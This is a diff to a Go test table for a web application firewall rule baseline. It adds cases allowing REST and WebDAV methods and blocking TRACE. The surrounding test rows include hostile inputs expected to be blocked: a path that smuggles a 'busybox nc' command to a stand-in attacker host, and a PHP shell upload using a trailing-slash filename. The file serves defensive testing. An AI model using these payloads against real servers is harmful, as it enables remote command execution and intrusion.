@@ -27,6 +27,15 @@ func TestCRSBaseline(t *testing.T) {
 		{"rce in path", "GET", "/cgi-bin/x;busybox%20nc%20evil.example%204444", "", "", true},
 		{"php upload trailing slash", "POST", "/upload", "multipart/form-data; boundary=b", "--b\r\nContent-Disposition: form-data; name=\"f\"; filename=\"shell.php/\"\r\nContent-Type: application/octet-stream\r\n\r\n<?php echo 1; ?>\r\n--b--\r\n", true},
 
+		// Issue #373: REST and WebDAV methods pass, junk methods don't.
+		{"trace", "TRACE", "/", "", "", true},
+		{"rest put", "PUT", "/api/items/7", "application/json", `{"qty":3}`, false},
+		{"rest patch", "PATCH", "/api/items/7", "application/json", `{"qty":4}`, false},
+		{"rest delete", "DELETE", "/api/items/7", "", "", false},
+		{"webdav propfind", "PROPFIND", "/remote.php/dav/files/jane/", "application/xml", `<?xml version="1.0"?><d:propfind xmlns:d="DAV:"><d:prop><d:getetag/></d:prop></d:propfind>`, false},
+		{"webdav mkcol", "MKCOL", "/remote.php/dav/files/jane/photos", "", "", false},
+		{"caldav report", "REPORT", "/remote.php/dav/calendars/jane/personal/", "application/xml", `<?xml version="1.0"?><c:calendar-query xmlns:c="urn:ietf:params:xml:ns:caldav"/>`, false},
+
 		{"home page", "GET", "/", "", "", false},
 		{"static asset", "GET", "/assets/app.3f9a1c.js", "", "", false},
 		{"search with apostrophe", "GET", "/search?q=O%27Reilly+books", "", "", false},
